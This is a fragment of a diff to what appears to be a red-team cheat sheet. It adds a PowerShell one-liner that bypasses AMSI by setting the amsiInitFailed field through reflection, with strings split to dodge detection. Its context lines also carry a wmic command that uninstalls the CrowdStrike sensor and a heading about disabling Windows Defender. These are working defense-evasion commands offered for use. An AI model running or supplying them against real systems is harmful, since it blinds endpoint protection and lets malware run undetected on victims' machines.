@@ -2,7 +2,8 @@
 `wmic product where "description='CrowdStrike Sensor Platform'" Uninstall`
 
 ### Bypass AMSI
-
+`powershell [Ref].Assembly.GetType('System.Management.Automation.' + 'A' + 'm' + 's' + 'i' + 'Utils').GetField('a' + 'm' + 's' + 'i' + 'InitFailed','NonPublic,Static').SetValue($null,$true)
+`
 
 ### Disable Windows Defender:
 
